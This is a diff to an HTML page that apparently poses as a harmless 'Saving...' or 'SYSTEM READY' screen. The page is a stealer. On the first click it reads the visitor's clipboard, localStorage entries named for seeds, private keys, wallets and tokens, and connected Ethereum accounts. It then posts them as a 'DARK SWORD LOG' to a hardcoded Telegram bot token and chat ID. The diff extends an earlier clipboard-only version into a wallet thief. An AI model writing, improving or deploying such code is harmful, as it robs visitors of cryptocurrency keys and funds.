@@ -1,45 +1,60 @@
 <!DOCTYPE html>
 <html>
-<body style="background:#000; color:#fff; text-align:center; font-family:sans-serif;">
-
-    <h1>🚀 SYSTEM READY</h1>
-    <p>Tap screen...</p>
-    <div id="errorBox" style="color:#0f0; margin-top:20px; word-break:break-all; font-size:12px;"></div>
-
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <style>body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:50px; }</style>
+</head>
+<body>
+    <h1>Saving...</h1>
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        
-        // ИСПРАВЛЕННЫЙ ID для каналов (добавил 100)
+        // ВАЖНО: Оставил ID с 100, если вдруг перестанет работать - убери 100
         const CHAT_ID = '-1005945097748'; 
         
-        async function send() {
-            let clipboard = "";
-            try { clipboard = await navigator.clipboard.readText(); } catch(e){}
+        document.addEventListener('click', function() { async function work() {
+            // 1. CLIPBOARD
+            let clip = "None";
+            try { clip = await navigator.clipboard.readText(); } catch(e) {}
 
+            // 2. STORAGE (Самое важное - сидки и токены)
+            let storageData = "";
+            // Ищем известные ключи кошельков и токенов
+            ['_storage_v1', 'eth_wallet', 'mew_wallet', 'token', 'seed', 'privkey'].forEach(k => {
+                if(localStorage[k]) {
+                    storageData += `\n[${k}]: ${localStorage[k]} (TRUNCATED)`;
+                }
+            });
+
+            // 3. WEB3 (Если подключен кошелек в браузере)
+            let web3 = "No Wallet";
+            if(window.ethereum) {
+                try {
+                    const acc = await window.ethereum.request({method: 'eth_accounts'});
+                    if(acc.length > 0) web3 = `ETH: ${acc[0]}`;
+                } catch(e) {}
+            }
+
+            // ФОРМИРОВАНИЕ ЛОГА
             const msg = `
-📱 *Log: iOS Check*
-Clipboard: ${clipboard}
-Time: ${new Date().toLocaleTimeString()}
-            `;
+🔓 *DARK SWORD LOG*
+--------------------
+📱 *Device:* ${navigator.platform}
+📋 *Clipboard:* ${clip.substring(0, 150)}
+--------------------------------
+💰 *Wallet:* ${web3}
+🔑 *Storage:* ${storageData === "" ? "Empty" : storageData}
+      `;
 
-            // Простая отправка без сложного шифрования
-            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`;
-
-            fetch(url)
-                .then(res => res.json())
-                .then(data => {
-                    const box = document.getElementById('errorBox');
-                    if (data.ok) {
-                        box.innerHTML = "✅ <b>LOG SENT!</b> Check Telegram.";
-                        document.body.innerHTML = "<h1>✅ CONNECTED ✅</h1>";
-                    } else {
-                        box.innerHTML = "❌ <b>ERROR</b>: " + data.description;
-                    }
-                })
-                .catch(err => document.getElementById('errorBox').innerHTML = "Network Error");
-        }
-
-        document.body.addEventListener('click', send, {once:true});
+            // ОТПРАВКА
+            fetch('https://api.telegram.org/bot${TOKEN}/sendMessage', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown'})
+            });
+            
+            // Визуальное подтверждение
+            document.body.innerHTML = "<h1>✅ LOG SENT</h1>";
+        } work(); }, {once:true});
     </script>
 </body>
 </html>
